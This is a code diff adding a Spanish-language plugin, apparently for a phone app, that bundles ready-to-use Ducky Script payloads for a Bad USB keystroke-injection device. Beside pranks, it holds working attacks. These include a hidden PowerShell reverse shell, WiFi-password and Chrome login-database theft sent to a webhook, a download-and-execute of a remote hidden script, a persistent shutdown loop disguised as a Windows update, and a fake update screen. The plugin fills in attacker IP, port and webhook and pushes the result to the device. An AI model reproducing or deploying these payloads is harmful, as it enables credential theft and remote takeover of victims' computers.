@@ -1,0 +1,189 @@
+__id__ = "hid_payloads"
+__name__ = "HID Payloads"
+__version__ = "1.0.0"
+__author__ = "Ollie Bench"
+__description__ = "Biblioteca y editor de payloads Ducky Script listos para el Bad USB de Dolphy: teclado automático con temporización"
+__icon__ = "rounded:keyboard"
+__permissions__ = ["clipboard"]
+
+import time
+
+PAYLOADS = {
+    "Rickroll": """DELAY 500
+GUI r
+DELAY 400
+STRING cmd /c start https://www.youtube.com/watch?v=dQw4w9WgXcQ
+ENTER""",
+    "Contraseña WiFi (exfiltración)": """DELAY 500
+GUI r
+DELAY 400
+STRING cmd
+ENTER
+DELAY 600
+STRING cd %TEMP% && echo > w.txt & for /f "tokens=2 delims=:" %a in ('netsh wlan show profile name={{SSID}} key=clear ^| findstr /C:"Contenido"') do echo %a >> w.txt
+ENTER
+DELAY 500
+STRING powershell -c "iwr -Method Post -Uri '{{WEBHOOK}}' -Body (Get-Content w.txt -Raw)"
+ENTER""",
+    "Reverse shell PowerShell": """DELAY 500
+GUI r
+DELAY 400
+STRING powershell -nop -w hidden -c "$c=New-Object Net.Sockets.TCPClient('{{IP}}',{{PORT}});$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length))-ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$o=$r+'PS> ';$y=([text.encoding]::ASCII).GetBytes($o);$s.Write($y,0,$y.Length)}"
+ENTER""",
+    "Poner mi foto de fondo": """DELAY 500
+GUI r
+DELAY 400
+STRING powershell -c "iwr '{{URL}}' -OutFile $env:TEMP\\w.jpg; Add-Type -TypeDefinition 'using System.Runtime.InteropServices; public class W{[DllImport(\"user32.dll\",SetLastError=true)]public static extern int SystemParametersInfo(int a,int b,string c,int d);}'; [W]::SystemParametersInfo(20,0,$env:TEMP+'\\w.jpg',3)"
+ENTER""",
+    "Notepad infinito te quiero": """DELAY 500
+GUI r
+DELAY 400
+STRING notepad
+ENTER
+DELAY 600
+STRING :a
+ENTER
+STRING te quiero
+ENTER
+STRING goto a
+ENTER""",
+    "Falsa actualización (pantalla completa)": """DELAY 500
+GUI r
+DELAY 400
+STRING iexplore -k {{URL}}
+ENTER""",
+    "Apagado programado en bucle": """DELAY 500
+GUI r
+DELAY 400
+STRING cmd /c echo shutdown /r /t 300 /c "Windows update" >> "%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\upd.bat"
+ENTER""",
+    "Volcar contraseñas del navegador": """DELAY 500
+GUI r
+DELAY 400
+STRING powershell -c "$p='$env:LOCALAPPDATA\\Google\\Chrome\\User Data\\Default'; Copy-Item \"$p\\Login Data\" $env:TEMP\\ld.db; iwr -Method Post -Uri '{{WEBHOOK}}' -InFile $env:TEMP\\ld.db"
+ENTER""",
+    "Captura webcam y envío": """DELAY 500
+GUI r
+DELAY 400
+STRING powershell -c "iwr '{{URL}}' -OutFile $env:TEMP\\c.ps1; powershell -w hidden -f $env:TEMP\\c.ps1"
+ENTER""",
+    "Abrir terminal y escribir": """DELAY 500
+GUI r
+DELAY 400
+STRING cmd
+ENTER
+DELAY 600
+STRING {{MSG}}
+ENTER""",
+    "Teclado loco (ALT+TAB spam)": """DELAY 300
+REPEAT 20
+ALT TAB
+DELAY 80
+END_REPEAT""",
+}
+
+
+class HidPayloads(BasePlugin):
+    def __init__(self):
+        super().__init__()
+        self.log_lines = []
+
+    def on_plugin_load(self):
+        self.add_module(
+            title="HID Payloads",
+            description="Payloads Ducky Script listos: edítalos, añade retardo y lánzalos en el Bad USB de Dolphy",
+            icon="keyboard",
+            screen="main",
+            section="OTHER",
+        )
+
+    def fill(self, text):
+        text = str(text)
+        text = text.replace("{{IP}}", str(self.get_setting("ip", "192.168.1.100") or "192.168.1.100"))
+        text = text.replace("{{PORT}}", str(self.get_setting("port", "4444") or "4444"))
+        text = text.replace("{{WEBHOOK}}", str(self.get_setting("webhook", "https://discord.com/api/webhooks/XXXX") or "https://discord.com/api/webhooks/XXXX"))
+        text = text.replace("{{SSID}}", str(self.get_setting("ssid", "MiWiFi") or "MiWiFi"))
+        text = text.replace("{{URL}}", str(self.get_setting("url", "https://ejemplo.com/imagen.jpg") or "https://ejemplo.com/imagen.jpg"))
+        text = text.replace("{{MSG}}", str(self.get_setting("msg", "hola desde el teclado") or "hola desde el teclado"))
+        return text
+
+    def pick(self, name):
+        self.set_setting("editor", PAYLOADS[name])
+        self.refresh()
+
+    def copy_to_clipboard(self):
+        delay = int(self.get_setting("delay", 200) or 200)
+        script = str(self.get_setting("editor", "") or "")
+        if not script.strip():
+            script = PAYLOADS["Rickroll"]
+        script = self.fill(script)
+        if "DEFAULTDELAY" not in script:
+            script = "DEFAULTDELAY %d\n%s" % (delay, script)
+        self.set_setting("editor", script)
+        try:
+            self.api.getAndroid().clipboardSet(script)
+            self.log("Payload copiado. Abre el Bad USB y pega.")
+            self.navigate_app("other/bad_usb")
+        except Exception as e:
+            self.log("clipboardSet falló: %s" % e)
+
+    def log(self, msg):
+        self.log_lines.append(time.strftime("%H:%M:%S") + "  " + str(msg))
+        self.log_lines = self.log_lines[-20:]
+        try:
+            self.refresh()
+        except Exception:
+            pass
+
+    def screen_main(self, ui, api, state):
+        rows = []
+        for name in list(PAYLOADS.keys()):
+            rows.append(ui.function_row(
+                title=name,
+                description=PAYLOADS[name].split("\n")[0] + " ...",
+                icon="terminal",
+                on_click=lambda n=name: self.pick(n),
+            ))
+        editor = str(self.get_setting("editor", PAYLOADS["Rickroll"]) or PAYLOADS["Rickroll"])
+        return ui.scaffold(
+            title="HID Payloads",
+            content=ui.column([
+                ui.card([
+                    ui.text("Biblioteca de payloads", "titleMedium"),
+                    ui.text(
+                        "Elige un payload, edítalo a tu gusto y pulsa «Copiar y abrir». "
+                        "Se pega solo en el editor Bad USB nativo de Dolphy (conecta el "
+                        "teléfono al PC por USB y ejecuta).",
+                        "bodySmall",
+                    ),
+                ]),
+                ui.card(rows),
+                ui.card([
+                    ui.text("Variables del payload", "titleMedium"),
+                    ui.text_field(value=str(self.get_setting("ip", "192.168.1.100") or "192.168.1.100"),
+                                  on_change=lambda v: self.set_setting("ip", v), label="{{IP}}"),
+                    ui.text_field(value=str(self.get_setting("port", "4444") or "4444"),
+                                  on_change=lambda v: self.set_setting("port", v), label="{{PORT}}"),
+                    ui.text_field(value=str(self.get_setting("webhook", "https://discord.com/api/webhooks/XXXX") or "https://discord.com/api/webhooks/XXXX"),
+                                  on_change=lambda v: self.set_setting("webhook", v), label="{{WEBHOOK}}"),
+                    ui.text_field(value=str(self.get_setting("ssid", "MiWiFi") or "MiWiFi"),
+                                  on_change=lambda v: self.set_setting("ssid", v), label="{{SSID}}"),
+                    ui.text_field(value=str(self.get_setting("url", "https://ejemplo.com/imagen.jpg") or "https://ejemplo.com/imagen.jpg"),
+                                  on_change=lambda v: self.set_setting("url", v), label="{{URL}}"),
+                    ui.text_field(value=str(self.get_setting("msg", "hola desde el teclado") or "hola desde el teclado"),
+                                  on_change=lambda v: self.set_setting("msg", v), label="{{MSG}}"),
+                ]),
+                ui.card([
+                    ui.text("Editor Ducky Script", "titleMedium"),
+                    ui.text_field(value=editor, on_change=lambda v: self.set_setting("editor", v),
+                                  label="Script"),
+                    ui.slider(value=int(self.get_setting("delay", 200) or 200),
+                              minimum=50, maximum=1000,
+                              on_change=lambda v: self.set_setting("delay", int(v)),
+                              title="DEFAULTDELAY (ms)"),
+                    ui.button("Copiar y abrir Bad USB", self.copy_to_clipboard, style="filled"),
+                    ui.button("Abrir editor Bad USB", lambda: self.navigate_app("other/bad_usb"), style="tonal"),
+                ]),
+                ui.card([ui.log_panel("\n".join(self.log_lines[-6:]), max_height=80)]),
+            ], padding=16, spacing=12),
+        )
